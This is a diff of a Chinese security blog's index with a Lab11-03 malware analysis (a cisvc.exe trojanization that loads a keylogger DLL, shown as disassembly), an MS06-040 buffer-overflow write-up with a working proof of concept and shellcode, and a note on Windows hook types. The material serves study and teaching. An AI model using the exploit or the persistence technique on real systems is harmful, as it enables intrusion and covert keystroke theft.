+.text:0040107F                 push    0               ; hTemplateFile.text:00401081                 push    80h             ; dwFlagsAndAttributes.text:00401086                 push    4               ; dwCreationDisposition.text:00401088                 push    0               ; lpSecurityAttributes.text:0040108A                 push    1               ; dwShareMode.text:0040108C                 push    0C0000000h      ; dwDesiredAccess.text:00401091                 mov     eax, [ebp+lpFileName].text:00401094                 push    eax             ; lpFileName.text:00401095                 call    ds:CreateFileA.text:0040109B                 mov     [ebp+hFile], eax.text:0040109E                 cmp     [ebp+hFile], 0FFFFFFFFh.text:004010A2                 jnz     short get_handle_4010AC
+
+获取程序的句柄：
+.text:004010AC get_handle_4010AC:                      ; CODE XREF: write_shellcode_401070+32↑j.text:004010AC                 push    0               ; lpFileSizeHigh.text:004010AE                 mov     ecx, [ebp+hFile].text:004010B1                 push    ecx             ; hFile.text:004010B2                 call    ds:GetFileSize.text:004010B8                 mov     [ebp+dwMaximumSizeLow], eax.text:004010BB                 push    0               ; lpName.text:004010BD                 mov     edx, [ebp+dwMaximumSizeLow].text:004010C0                 push    edx             ; dwMaximumSizeLow.text:004010C1                 push    0               ; dwMaximumSizeHigh.text:004010C3                 push    4               ; flProtect.text:004010C5                 push    0               ; lpFileMappingAttributes.text:004010C7                 mov     eax, [ebp+hFile].text:004010CA                 push    eax             ; hFile.text:004010CB                 call    ds:CreateFileMappingA.text:004010D1                 mov     [ebp+hFileMappingObject], eax.text:004010D4                 cmp     [ebp+hFileMappingObject], 0FFFFFFFFh.text:004010D8                 jnz     short loc_4010EC.text:004010DA                 mov     ecx, [ebp+hFile].text:004010DD                 push    ecx             ; hObject.text:004010DE                 call    ds:CloseHandle.text:004010E4                 or      eax, 0FFFFFFFFh.text:004010E7                 jmp     exit_4012C5
+
+设置读写权限：
+.text:004010EC set_permission_4010EC:                  ; CODE XREF: write_shellcode_401070+68↑j.text:004010EC                 mov     edx, [ebp+dwMaximumSizeLow].text:004010EF                 push    edx             ; dwNumberOfBytesToMap.text:004010F0                 push    0               ; dwFileOffsetLow.text:004010F2                 push    0               ; dwFileOffsetHigh.text:004010F4                 push    6               ; dwDesiredAccess.text:004010F6                 mov     eax, [ebp+hFileMappingObject].text:004010F9                 push    eax             ; hFileMappingObject.text:004010FA                 call    ds:MapViewOfFile.text:00401100                 mov     [ebp+lpBaseAddress], eax.text:00401103                 cmp     [ebp+lpBaseAddress], 0.text:00401107                 jnz     short loc_40112F.text:00401109                 mov     ecx, [ebp+hFile].text:0040110C                 push    ecx             ; hObject.text:0040110D                 call    ds:CloseHandle.text:00401113                 mov     edx, [ebp+hFileMappingObject].text:00401116                 push    edx             ; hObject.text:00401117                 call    ds:CloseHandle.text:0040111D                 mov     eax, [ebp+lpBaseAddress].text:00401120                 push    eax             ; lpBaseAddress.text:00401121                 call    ds:UnmapViewOfFile.text:00401127                 or      eax, 0FFFFFFFFh.text:0040112A                 jmp     exit_4012C5
+
+修改cisvc.exe：
+if ( (v6[4] - v6[2]) &gt;= 0x13A )&#123;  v3 = v6[2] + v6[5];  for ( i = 0; i &lt; 314; ++i )  &#123;    if ( *(&amp;loc_409030 + i) == 0x78      &amp;&amp; *(&amp;loc_409030 + i + 1) == 0x56      &amp;&amp; *(&amp;loc_409030 + i + 2) == 0x34      &amp;&amp; *(&amp;loc_409030 + i + 3) == 0x12 )    &#123;      *(&amp;loc_409030 + i) = v6[5] + *(v4 + 40) - *(v4 + 44) - (v3 + i + 4);      break;    &#125;  &#125;  qmemcpy(cisvc_addr + v3, &amp;loc_409030, 0x13Au);  *(v4 + 40) = *(v4 + 44) + v3 - v6[5];  CloseHandle(hFile);  CloseHandle(hFileMappingObject);  UnmapViewOfFile(cisvc_addr);  result = 0;&#125;
+
+添加内容的起始：
+.data:00409030 loc_409030:                             ; DATA XREF: write_shellcode_401070+19D↑r.data:00409030                                         ; write_shellcode_401070+1FF↑w ....data:00409030                 push    ebp.data:00409031                 mov     ebp, esp        ; DATA XREF: write_shellcode_401070+1AD↑r.data:00409031                                         ; write_shellcode_401070+1BD↑r.data:00409033                 sub     esp, 40h        ; DATA XREF: write_shellcode_401070+1CD↑r.data:00409039                 jmp     loc_409134.data:00409134 loc_409134:                             ; CODE XREF: .data:00409039↑j.data:00409134                 call    sub_4090DD                              .data:004090DD sub_4090DD      proc near               ; CODE XREF: .data:loc_409134↓p                              .data:004090DD                 pop     ebx                              .data:004090DE                 call    sub_4090BC                              .data:004090E3                 mov     edx, eax                              .data:004090E5                 push    753A4FCh                              .data:004090EA                 push    edx                              .data:004090EB                 call    sub_40905F                              .data:004090F0                 mov     [ebp-4], eax                              .data:004090F3                 push    7C0DFCAAh                              .data:004090F8                 push    edx                              .data:004090F9                 call    sub_40905F                              .data:004090FE                 mov     [ebp-0Ch], eax                              .data:00409101                 lea     eax, [ebx+0]                              .data:00409107                 push    0                              .data:0040910C                 push    0                              .data:00409111                 push    eax                              .data:00409112                 call    dword ptr [ebp-4]                              .data:00409115                 mov     [ebp-10h], eax                              .data:00409118                 lea     eax, [ebx+24h]                              .data:0040911E                 push    eax                              .data:0040911F                 mov     eax, [ebp-10h]                              .data:00409122                 push    eax                              .data:00409123                 call    dword ptr [ebp-0Ch]                              .data:00409126                 mov     [ebp-8], eax                              .data:00409129                 call    dword ptr [ebp-8]                              .data:0040912C                 mov     esp, ebp                              .data:0040912E                 pop     ebp                              .data:0040912F                 jmp     near ptr 1274E7ACh                              .data:0040912F sub_4090DD      endp
+
+修改后的cisvc.exe的首先会调用一个函数：
+.text:01001AF9 8D 83 00 00 00 00                       lea     eax, [ebx+0].text:01001AFF 68 00 00 00 00                          push    0.text:01001B04 68 00 00 00 00                          push    0.text:01001B09 50                                      push    eax.text:01001B0A FF 55 FC                                call    dword ptr [ebp-4]
+
+动态调试下：
+01001AFF   .  68 00000000   push 0x001001B04   .  68 00000000   push 0x001001B09   .  50            push eax                                 ;  cisvc.01001B3101001B0A   .  FF55 FC       call dword ptr ss:[ebp-0x4]              ;  kernel32.LoadLibraryExA
+
+即：
+LoadLibraryExA(cisvc.01001B31,0,0);
+
+此时cisvc.01001B31为C:\WINDOWS\System32\inet_epar32.dll：
+01001B31  43 3A 5C 57 49 4E 44 4F  C:\WINDO01001B39  57 53 5C 53 79 73 74 65  WS\Syste01001B41  6D 33 32 5C 69 6E 65 74  m32\inet01001B49  5F 65 70 61 72 33 32 2E  _epar32.01001B51  64 6C 6C 00 7A 7A 7A 36  dll.zzz601001B59  39 38 30 36 35 38 32     9806582
+
+用于加载Lab11-03.dll复制inet_epar32.dll。
+然后获取inet_epar32.dll中的函数zzz69806582并调用：
+01001B16   .  50            push eax                                 ;  inet_epa.zzz6980658201001B17   .  8B45 F0       mov eax,dword ptr ss:[ebp-0x10]          ;  inet_epa.1000000001001B1A   .  50            push eax                                 ;  inet_epa.zzz6980658201001B1B   .  FF55 F4       call dword ptr ss:[ebp-0xC]              ;  kernel32.GetProcAddress01001B1E   .  8945 F8       mov dword ptr ss:[ebp-0x8],eax           ;  inet_epa.zzz6980658201001B21   .  FF55 F8       call dword ptr ss:[ebp-0x8]              ;  inet_epa.zzz69806582
+
+Lab11-03.exe修改完cisvc后启动该服务：
+.text:00401310 83 C4 04                                add     esp, 4.text:00401313 68 74 91 40 00                          push    offset aNetStartCisvc ; &quot;net start cisvc&quot;.text:00401318 E8 9F 00 00 00                          call    _system
+
+Lab11-03.dll中的zzz69806582函数首先创建一个线程调用一个函数：
+.text:10001544                 push    0               ; lpThreadId.text:10001546                 push    0               ; dwCreationFlags.text:10001548                 push    0               ; lpParameter.text:1000154A                 push    offset StartAddress_oneinstance ; lpStartAddress
+
+StartAddress_oneinstance函数首先创建一个互斥量以确保只有一个实例运行：
+.text:10001475                 push    offset Name     ; &quot;MZ&quot;.text:1000147A                 push    0               ; bInheritHandle.text:1000147C                 push    1F0001h         ; dwDesiredAccess.text:10001481                 call    ds:OpenMutexA...................text:1000149D                 push    offset Name     ; &quot;MZ&quot;.text:100014A2                 push    1               ; bInitialOwner.text:100014A4                 push    0               ; lpMutexAttributes.text:100014A6                 call    ds:CreateMutexA
+
+创建一个C:\WINDOWS\System32\kernel64x.dll文件：
+.text:100014BD                 push    0               ; hTemplateFile.text:100014BF                 push    80h             ; dwFlagsAndAttributes.text:100014C4                 push    4               ; dwCreationDisposition.text:100014C6                 push    0               ; lpSecurityAttributes.text:100014C8                 push    1               ; dwShareMode.text:100014CA                 push    0C0000000h      ; dwDesiredAccess.text:100014CF                 push    offset FileName ; &quot;C:\\WINDOWS\\System32\\kernel64x.dll&quot;.text:100014D4                 call    ds:CreateFileA
+
+关键函数get_input_10001380用于击键记录：
+.text:1000150D                 push    edx.text:1000150E                 call    get_input_10001380
+
+kernel64x.dll中存放的即为记录的输入内容：
+
+Q1：使用基础静态分析过程，你可以发现什么有趣的线索？lab11-03.exe包含以下一些字符串：
+.rdata:004084F8	00000013	C	GetLastActivePopup.rdata:0040850C	00000010	C	GetActiveWindow.rdata:0040851C	0000000C	C	MessageBoxA.rdata:00408528	0000000B	C	user32.dll.rdata:004086EE	0000000D	C	KERNEL32.dll.data:00409139	00000024	C	C:\\WINDOWS\\System32\\inet_epar32.dll.data:0040915D	0000000C	C	zzz69806582.data:0040916C	00000006	C	.text.data:00409174	00000010	C	net start cisvc.data:00409184	00000017	C	C:\\WINDOWS\\System32\\%s.data:0040919C	0000000A	C	cisvc.exe.data:004091A8	0000000D	C	Lab11-03.dll.data:004091B8	00000024	C	C:\\WINDOWS\\System32\\inet_epar32.dll
+
+说明该程序可能会修改cisvc.exe，使用Lab11-03.dll，创建C:\WINDOWS\System32\inet_epar32.dll。
+lab11-03.dll导入以下一些函数：
+100070F8		GetAsyncKeyState	USER32100070F0		GetForegroundWindow	USER32
+
+说明该dll可能包含击键记录器的功能。
+Q2：当运行这个代码的时，发生了什么？恶意代码将Lab11-03.dll复制为C:\WINDOWS\System32\inet_epar32.dll，修改了cisvc.exe，开启了cisvc功能，并通过dll的zzz69806582来记录键盘输入到C:\WINDOWS\System32\kernel64x.dll。
+Q3：Lab11-03.exe如何安装Lab11-03.dll使其长期驻留？将Lab11-03.dll复制为C:\WINDOWS\System32\inet_epar32.dll，然后通过修改系统的cisvc.exe程序，并开启cisvc服务来保持Lab11-03.dll常驻。
+Q4：这个恶意代码感染Windows系统的哪个文件？感染了C:\WINDOWS\System32\cisvc.exe。
+Q5：Lab11-03.dll做了什么？记录键盘和窗口输入，并保存在C:\WINDOWS\System32\kernel64x.dll中。
+Q6：这个恶意代码将收集的数据存放在何处？保存在C:\WINDOWS\System32\kernel64x.dll中。
 ]]></content>
       <categories>
         <category>恶意代码分析实战</category>
@@ -13211,6 +13211,48 @@ dword_1000B0A0处结构体：
       </tags>
   </entry>
   <entry>
+    <title>ms06-040分析</title>
+    <url>/2023/10/16/ms06-040%E5%88%86%E6%9E%90/</url>
+    <content><![CDATA[简要分析漏洞点存在为netapi32.dll中的NetpwPathCanonicalize()导出函数，NetpwPathCanonicalize()是netapi32.dll的一个导出函数，用于格式化网络路径字符串，它的原型如下：
+int NetpwPathCanonicalize (uint16 path[ ], // [in] path nameuint8 can_path[ ], // [out] canonicalized pathuint32 maxbuf, // [in] max size of can_pathuint16 prefix[ ], // [in] path prefixuint32* pathtype, // [in out] path typeuint32 pathflags // [in] path flags, 0 or 1);
+
+这是一个Unicode字符串处理函数，大体功能是：如果prefix串非空，将prefix串与path串用‘\’相连，并复制到输出串can_path中，输出串的容量为maxbuf字节大小：
+can_path=prefix+&quot;\&quot;+path
+
+触发漏洞的POC：
+#include&lt;windows.h&gt;typedef void (*MYPROC)(LPTSTR, char *, int, char *, long *, bool);int main()&#123;		char path[0x320];	char can_path[0x440];	int maxbuf=0x440;	char prefix[0x100];	long pathtype=44;	HINSTANCE LibHandle;	MYPROC Trigger;	char dll[ ] = &quot;./netapi32.dll&quot;;	char VulFunc[ ] = &quot;NetpwPathCanonicalize&quot;;	LibHandle = LoadLibrary(dll);	Trigger = (MYPROC) GetProcAddress(LibHandle, VulFunc);	memset(path,0,sizeof(path));	memset(path,&#x27;a&#x27;,sizeof(path)-2);	memset(prefix,0,sizeof(prefix));	memset(prefix,&#x27;b&#x27;,sizeof(prefix)-2);		(Trigger)(path,can_path,maxbuf,prefix,&amp;pathtype,0);	FreeLibrary(LibHandle);	return 0;&#125;
+
+POC说明：导入存在漏洞的netapi32.dll中的NetpwPathCanonicalize函数，将path和prefix设置的很长以触发漏洞。
+运行后报错，使用OD attach：
+
+EIP被覆盖为”aaaa”的ascii：0x61616161，可见传入的参数溢出，覆盖了EIP。
+算出VA：0x75107B13
+在这里程序再一次crash：
+
+在这个wscat的拼接函数完成后存储返回地址的地方（0x12F6A8）被覆盖：
+
+
+根据ECX总是指向栈开始的buff可以构造如下shellcode：
+shellcode+patch+(jmp ecx)
+call ecx：0x796DB16C
+修改后POC：
+#include&lt;windows.h&gt;typedef void (*MYPROC)(LPTSTR, char *, int, char *, long *, bool);char shellcode[]=&quot;\xFC\x68\x6A\x0A\x38\x1E\x68\x63\x89\xD1\x4F\x68\x32\x74\x91\x0C&quot;&quot;\x8B\xF4\x8D\x7E\xF4\x33\xDB\xB7\x04\x2B\xE3\x66\xBB\x33\x32\x53&quot;&quot;\x68\x75\x73\x65\x72\x54\x33\xD2\x64\x8B\x5A\x30\x8B\x4B\x0C\x8B&quot;&quot;\x49\x1C\x8B\x09\x8B\x69\x08\xAD\x3D\x6A\x0A\x38\x1E\x75\x05\x95&quot;&quot;\xFF\x57\xF8\x95\x60\x8B\x45\x3C\x8B\x4C\x05\x78\x03\xCD\x8B\x59&quot;&quot;\x20\x03\xDD\x33\xFF\x47\x8B\x34\xBB\x03\xF5\x99\x0F\xBE\x06\x3A&quot;&quot;\xC4\x74\x08\xC1\xCA\x07\x03\xD0\x46\xEB\xF1\x3B\x54\x24\x1C\x75&quot;&quot;\xE4\x8B\x59\x24\x03\xDD\x66\x8B\x3C\x7B\x8B\x59\x1C\x03\xDD\x03&quot;&quot;\x2C\xBB\x95\x5F\xAB\x57\x61\x3D\x6A\x0A\x38\x1E\x75\xA9\x33\xDB&quot;&quot;\x53\x68\x74\x65\x73\x74\x68\x6D\x69\x78\x69\x8B\xC4\x53\x50\x50&quot;&quot;\x53\xFF\x57\xFC\x53\xFF\x57\xF8&quot;;int main()&#123;		char path[0x320];	char can_path[0x440];	int maxbuf=0x440;	char prefix[0x100];	long pathtype=44;	HINSTANCE LibHandle;	MYPROC Trigger;	char dll[ ] = &quot;./netapi32.dll&quot;;	char VulFunc[ ] = &quot;NetpwPathCanonicalize&quot;;		LibHandle = LoadLibrary(dll);	//__asm int 3;	Trigger = (MYPROC) GetProcAddress(LibHandle, VulFunc);	memset(path,0,sizeof(path));	memset(path,&#x27;a&#x27;,sizeof(path)-2);	memset(prefix,0,sizeof(prefix));	memset(prefix,&#x27;b&#x27;,sizeof(prefix)-2);		memcpy(prefix,shellcode,168);	path[0x318]=0x6C;// address of CALL ECX	path[0x319]=0xB1;	path[0x31A]=0x6D;	path[0x31B]=0x79;	(Trigger)(path,can_path,maxbuf,prefix ,&amp;pathtype,0);	FreeLibrary(LibHandle);	return 0;&#125;
+
+攻击成功：
+
+静态分析结果：
+
+按照ASCII字符开辟空间，按照Unicode字符来检查边界是漏洞的根本原因。
+]]></content>
+      <categories>
+        <category>pwn</category>
+      </categories>
+      <tags>
+        <tag>漏洞分析</tag>
+        <tag>Windows</tag>
+      </tags>
+  </entry>
+  <entry>
     <title>内存马插件测试</title>
     <url>/2023/10/16/memshell_test/</url>
     <content><![CDATA[内存马插件测试文档测试目的使用腾讯云主机安全测试内存马检测情况，测试的范围包括在Java Web服务中注入内存马几类常见情况：
@@ -13281,48 +13323,6 @@ Java内存马插件即会告警：
         <tag>Java安全</tag>
         <tag>内存马</tag>
         <tag>腾讯云主机安全</tag>
-      </tags>
-  </entry>
-  <entry>
-    <title>ms06-040分析</title>
-    <url>/2023/10/16/ms06-040%E5%88%86%E6%9E%90/</url>
-    <content><![CDATA[简要分析漏洞点存在为netapi32.dll中的NetpwPathCanonicalize()导出函数，NetpwPathCanonicalize()是netapi32.dll的一个导出函数，用于格式化网络路径字符串，它的原型如下：
-int NetpwPathCanonicalize (uint16 path[ ], // [in] path nameuint8 can_path[ ], // [out] canonicalized pathuint32 maxbuf, // [in] max size of can_pathuint16 prefix[ ], // [in] path prefixuint32* pathtype, // [in out] path typeuint32 pathflags // [in] path flags, 0 or 1);
-
-这是一个Unicode字符串处理函数，大体功能是：如果prefix串非空，将prefix串与path串用‘\’相连，并复制到输出串can_path中，输出串的容量为maxbuf字节大小：
-can_path=prefix+&quot;\&quot;+path
-
-触发漏洞的POC：
-#include&lt;windows.h&gt;typedef void (*MYPROC)(LPTSTR, char *, int, char *, long *, bool);int main()&#123;		char path[0x320];	char can_path[0x440];	int maxbuf=0x440;	char prefix[0x100];	long pathtype=44;	HINSTANCE LibHandle;	MYPROC Trigger;	char dll[ ] = &quot;./netapi32.dll&quot;;	char VulFunc[ ] = &quot;NetpwPathCanonicalize&quot;;	LibHandle = LoadLibrary(dll);	Trigger = (MYPROC) GetProcAddress(LibHandle, VulFunc);	memset(path,0,sizeof(path));	memset(path,&#x27;a&#x27;,sizeof(path)-2);	memset(prefix,0,sizeof(prefix));	memset(prefix,&#x27;b&#x27;,sizeof(prefix)-2);		(Trigger)(path,can_path,maxbuf,prefix,&amp;pathtype,0);	FreeLibrary(LibHandle);	return 0;&#125;
-
-POC说明：导入存在漏洞的netapi32.dll中的NetpwPathCanonicalize函数，将path和prefix设置的很长以触发漏洞。
-运行后报错，使用OD attach：
-
-EIP被覆盖为”aaaa”的ascii：0x61616161，可见传入的参数溢出，覆盖了EIP。
-算出VA：0x75107B13
-在这里程序再一次crash：
-
-在这个wscat的拼接函数完成后存储返回地址的地方（0x12F6A8）被覆盖：
-
-
-根据ECX总是指向栈开始的buff可以构造如下shellcode：
-shellcode+patch+(jmp ecx)
-call ecx：0x796DB16C
-修改后POC：
-#include&lt;windows.h&gt;typedef void (*MYPROC)(LPTSTR, char *, int, char *, long *, bool);char shellcode[]=&quot;\xFC\x68\x6A\x0A\x38\x1E\x68\x63\x89\xD1\x4F\x68\x32\x74\x91\x0C&quot;&quot;\x8B\xF4\x8D\x7E\xF4\x33\xDB\xB7\x04\x2B\xE3\x66\xBB\x33\x32\x53&quot;&quot;\x68\x75\x73\x65\x72\x54\x33\xD2\x64\x8B\x5A\x30\x8B\x4B\x0C\x8B&quot;&quot;\x49\x1C\x8B\x09\x8B\x69\x08\xAD\x3D\x6A\x0A\x38\x1E\x75\x05\x95&quot;&quot;\xFF\x57\xF8\x95\x60\x8B\x45\x3C\x8B\x4C\x05\x78\x03\xCD\x8B\x59&quot;&quot;\x20\x03\xDD\x33\xFF\x47\x8B\x34\xBB\x03\xF5\x99\x0F\xBE\x06\x3A&quot;&quot;\xC4\x74\x08\xC1\xCA\x07\x03\xD0\x46\xEB\xF1\x3B\x54\x24\x1C\x75&quot;&quot;\xE4\x8B\x59\x24\x03\xDD\x66\x8B\x3C\x7B\x8B\x59\x1C\x03\xDD\x03&quot;&quot;\x2C\xBB\x95\x5F\xAB\x57\x61\x3D\x6A\x0A\x38\x1E\x75\xA9\x33\xDB&quot;&quot;\x53\x68\x74\x65\x73\x74\x68\x6D\x69\x78\x69\x8B\xC4\x53\x50\x50&quot;&quot;\x53\xFF\x57\xFC\x53\xFF\x57\xF8&quot;;int main()&#123;		char path[0x320];	char can_path[0x440];	int maxbuf=0x440;	char prefix[0x100];	long pathtype=44;	HINSTANCE LibHandle;	MYPROC Trigger;	char dll[ ] = &quot;./netapi32.dll&quot;;	char VulFunc[ ] = &quot;NetpwPathCanonicalize&quot;;		LibHandle = LoadLibrary(dll);	//__asm int 3;	Trigger = (MYPROC) GetProcAddress(LibHandle, VulFunc);	memset(path,0,sizeof(path));	memset(path,&#x27;a&#x27;,sizeof(path)-2);	memset(prefix,0,sizeof(prefix));	memset(prefix,&#x27;b&#x27;,sizeof(prefix)-2);		memcpy(prefix,shellcode,168);	path[0x318]=0x6C;// address of CALL ECX	path[0x319]=0xB1;	path[0x31A]=0x6D;	path[0x31B]=0x79;	(Trigger)(path,can_path,maxbuf,prefix ,&amp;pathtype,0);	FreeLibrary(LibHandle);	return 0;&#125;
-
-攻击成功：
-
-静态分析结果：
-
-按照ASCII字符开辟空间，按照Unicode字符来检查边界是漏洞的根本原因。
-]]></content>
-      <categories>
-        <category>pwn</category>
-      </categories>
-      <tags>
-        <tag>漏洞分析</tag>
-        <tag>Windows</tag>
       </tags>
   </entry>
   <entry>
@@ -13566,196 +13566,6 @@ Explorer Shell扩展注入即鼠标右键的COM DLL，注册为Shell扩展后，
       </tags>
   </entry>
   <entry>
-    <title>note20200821</title>
-    <url>/2023/10/16/note20200821/</url>
-    <content><![CDATA[Hook的分类Address Hook即修改某些函数的地址，他们可能存放在某个函数表中，可能是存在例程中，可能是在MSR寄存器中，也可能是某个特点函数指针。
-
-
-各类表中的地址
-PE的IAT
-
-仅针对某个PE的模块的IAT进行Hook，想要对加载的所有模块起作用就必须变量进程内模块，对目标API进行Hook。
-
-PE的EAT
-
-EAT存放的是函数地址的偏移，所以想要使用针对EAT的Hook，就需要计算目标函数与修改后函数地址的偏。该方式的Hook进行后，所有试图通过输入表获取函数地址的行为都会收到影响。
-
-user32.dll的回调函数表
-
-user32.dll中的UER32!apfnDispatch的回调函数表存放了各种用于GUI的回调函数，当修改了这里的函数地址后，就可以进行Hook。
-
-IDT
-
-IDT即系统中断ID，IDT的基址存放在idtr寄存器中，表内项目数存放在idtl寄存器中，每个中断项的中断处理例程成为ISR。
-
-SSDT以及Shadow SSDT
-
-SSDT表即系统服务描述符表，在API调用系统服务处理时使用。Shadow SSDT表用于处理各种GUI服务。
-
-C++类的虚函数表
-
-即类中第一个地址，该地址为虚函数表的地址。
-
-COM接口的功能函数表
-
-COM接口函数都放在一个函数中，与虚函数表类似。
-处理例程地址
-DRIVER_OBJECT的MajorFunction及FastIo派遣例程地址。
-
-windows 7 x86调试结果：
-ntfs的DRIVER_OBJECT：
-2: kd&gt; !drvobj ntfsDriver object (86e1c660) is for: \FileSystem\NtfsDriver Extension List: (id , addr)Device Object list:8789c020  8723b638  2: kd&gt; dt _DRIVER_OBJECT 86e1c660nt!_DRIVER_OBJECT   +0x000 Type             : 0n4   +0x002 Size             : 0n168   +0x004 DeviceObject     : 0x8789c020 _DEVICE_OBJECT   +0x008 Flags            : 0x92   +0x00c DriverStart      : 0x890b0000 Void   +0x010 DriverSize       : 0x12f000   +0x014 DriverSection    : 0x8633b2b8 Void   +0x018 DriverExtension  : 0x86e1c708 _DRIVER_EXTENSION   +0x01c DriverName       : _UNICODE_STRING &quot;\FileSystem\Ntfs&quot;   +0x024 HardwareDatabase : 0x841b3250 _UNICODE_STRING &quot;\REGISTRY\MACHINE\HARDWARE\DESCRIPTION\SYSTEM&quot;   +0x028 FastIoDispatch   : 0x890ef900 _FAST_IO_DISPATCH   +0x02c DriverInit       : 0x891b39fa     long  Ntfs!GsDriverEntry+0   +0x030 DriverStartIo    : (null)    +0x034 DriverUnload     : (null)    +0x038 MajorFunction    : [28] 0x8915a832     long  Ntfs!NtfsFsdCreate+0
-
-MajorFunction函数表：
-2: kd&gt; dds 0x86e1c660+0x3886e1c698  8915a832 Ntfs!NtfsFsdCreate86e1c69c  83efcda3 nt!IopInvalidDeviceRequest86e1c6a0  8915b3d3 Ntfs!NtfsFsdClose86e1c6a4  890c3a7e Ntfs!NtfsFsdRead86e1c6a8  890c4599 Ntfs!NtfsFsdWrite86e1c6ac  891557af Ntfs!NtfsFsdDispatchWait86e1c6b0  890be078 Ntfs!NtfsFsdSetInformation86e1c6b4  891557af Ntfs!NtfsFsdDispatchWait86e1c6b8  891557af Ntfs!NtfsFsdDispatchWait86e1c6bc  8912fc7b Ntfs!NtfsFsdFlushBuffers86e1c6c0  8915600e Ntfs!NtfsFsdDispatch86e1c6c4  8915600e Ntfs!NtfsFsdDispatch86e1c6c8  8915ed28 Ntfs!NtfsFsdDirectoryControl86e1c6cc  89146244 Ntfs!NtfsFsdFileSystemControl86e1c6d0  8914fefd Ntfs!NtfsFsdDeviceControl86e1c6d4  83efcda3 nt!IopInvalidDeviceRequest86e1c6d8  89190847 Ntfs!NtfsFsdShutdown86e1c6dc  890cd49d Ntfs!NtfsFsdLockControl86e1c6e0  8915bc9e Ntfs!NtfsFsdCleanup86e1c6e4  83efcda3 nt!IopInvalidDeviceRequest86e1c6e8  8915600e Ntfs!NtfsFsdDispatch86e1c6ec  8915600e Ntfs!NtfsFsdDispatch86e1c6f0  83efcda3 nt!IopInvalidDeviceRequest86e1c6f4  83efcda3 nt!IopInvalidDeviceRequest86e1c6f8  83efcda3 nt!IopInvalidDeviceRequest86e1c6fc  891557af Ntfs!NtfsFsdDispatchWait86e1c700  891557af Ntfs!NtfsFsdDispatchWait86e1c704  89120517 Ntfs!NtfsFsdPnp86e1c708  86e1c66086e1c70c  0000000086e1c710  0000000186e1c714  000a0008
-
-FastIo函数表：
-2: kd&gt; dds 0x86e1c660+0x2886e1c688  890ef900 Ntfs!NtfsFastIoDispatch86e1c68c  891b39fa Ntfs!GsDriverEntry86e1c690  0000000086e1c694  0000000086e1c698  8915a832 Ntfs!NtfsFsdCreate86e1c69c  83efcda3 nt!IopInvalidDeviceRequest86e1c6a0  8915b3d3 Ntfs!NtfsFsdClose86e1c6a4  890c3a7e Ntfs!NtfsFsdRead86e1c6a8  890c4599 Ntfs!NtfsFsdWrite86e1c6ac  891557af Ntfs!NtfsFsdDispatchWait86e1c6b0  890be078 Ntfs!NtfsFsdSetInformation86e1c6b4  891557af Ntfs!NtfsFsdDispatchWait86e1c6b8  891557af Ntfs!NtfsFsdDispatchWait86e1c6bc  8912fc7b Ntfs!NtfsFsdFlushBuffers86e1c6c0  8915600e Ntfs!NtfsFsdDispatch86e1c6c4  8915600e Ntfs!NtfsFsdDispatch86e1c6c8  8915ed28 Ntfs!NtfsFsdDirectoryControl86e1c6cc  89146244 Ntfs!NtfsFsdFileSystemControl86e1c6d0  8914fefd Ntfs!NtfsFsdDeviceControl86e1c6d4  83efcda3 nt!IopInvalidDeviceRequest86e1c6d8  89190847 Ntfs!NtfsFsdShutdown86e1c6dc  890cd49d Ntfs!NtfsFsdLockControl86e1c6e0  8915bc9e Ntfs!NtfsFsdCleanup86e1c6e4  83efcda3 nt!IopInvalidDeviceRequest86e1c6e8  8915600e Ntfs!NtfsFsdDispatch86e1c6ec  8915600e Ntfs!NtfsFsdDispatch86e1c6f0  83efcda3 nt!IopInvalidDeviceRequest86e1c6f4  83efcda3 nt!IopInvalidDeviceRequest86e1c6f8  83efcda3 nt!IopInvalidDeviceRequest86e1c6fc  891557af Ntfs!NtfsFsdDispatchWait86e1c700  891557af Ntfs!NtfsFsdDispatchWait86e1c704  89120517 Ntfs!NtfsFsdPnp
-
-
-StartIo等特殊例程的地址。
-
-StartIo在atapi对象中：
-2: kd&gt; !drvobj atapiDriver object (874c6840) is for: \Driver\atapiDriver Extension List: (id , addr)(88db2006 86d89418)  Device Object list:874bb030  8749e028  87495028  8748c02887483028  8747a028  87471028  8746802887461028  87455028  8744c028  874430288743a028  87431028  87428028  8741f02887416028  8740d028  87404028  873fb028873f2028  873e9028  873e0028  873d7028873ce028  873c5028  873bc028  873b3028873aa028  873a3028  8739c028  863da028863de028  2: kd&gt; dt _DRIVER_OBJECT 874c6840nt!_DRIVER_OBJECT   +0x000 Type             : 0n4   +0x002 Size             : 0n168   +0x004 DeviceObject     : 0x874bb030 _DEVICE_OBJECT   +0x008 Flags            : 0x12   +0x00c DriverStart      : 0x88e13000 Void   +0x010 DriverSize       : 0x9000   +0x014 DriverSection    : 0x8633b6b0 Void   +0x018 DriverExtension  : 0x874c68e8 _DRIVER_EXTENSION   +0x01c DriverName       : _UNICODE_STRING &quot;\Driver\atapi&quot;   +0x024 HardwareDatabase : 0x841b3250 _UNICODE_STRING &quot;\REGISTRY\MACHINE\HARDWARE\DESCRIPTION\SYSTEM&quot;   +0x028 FastIoDispatch   : (null)    +0x02c DriverInit       : 0x88e1903e     long  atapi!GsDriverEntry+0   +0x030 DriverStartIo    : (null)    +0x034 DriverUnload     : 0x88daade6     void  ataport!IdePortUnload+0   +0x038 MajorFunction    : [28] 0x88daf8cc     long  ataport!PortWdmAlwaysStatusSuccessIrp+0
-
-
-OBJECT_TYPE中_OBJECT_TYOE_INITIALIZER包含的各种处理过程。
-
-特殊基础器中的地址Windows使用MSR寄存器组中的IA32_SYSNTER_EIP的值作为内核调用的入口，当在ntdll中调用汇编指令sysenter进入内核时，CPU会首先执行到这里。可以修改MSR寄存器中保存的快速调用入口函数地址。
-0: kd&gt; rdmsr 0x176msr[176] = 00000000`83e790c00: kd&gt; u 83e790c0nt!KiFastCallEntry:83e790c0 b923000000      mov     ecx,23h83e790c5 6a30            push    30h83e790c7 0fa1            pop     fs83e790c9 8ed9            mov     ds,cx83e790cb 8ec1            mov     es,cx83e790cd 648b0d40000000  mov     ecx,dword ptr fs:[40h]83e790d4 8b6104          mov     esp,dword ptr [ecx+4]83e790d7 6a23            push    23h
-
-特定的函数指针特定的函数指针存放在一个已知的地址中，如nt!IoCompleteRequest：
-0: kd&gt; u nt!IoCompleteRequestnt!IoCompleteRequest:83f14401 8bff            mov     edi,edi83f14403 55              push    ebp83f14404 8bec            mov     ebp,esp83f14406 8a550c          mov     dl,byte ptr [ebp+0Ch]83f14409 8b4d08          mov     ecx,dword ptr [ebp+8]83f1440c ff15605afa83    call    dword ptr [nt!pIofCompleteRequest (83fa5a60)];函数存在指针中83f14412 5d              pop     ebp83f14413 c20800          ret     8
-
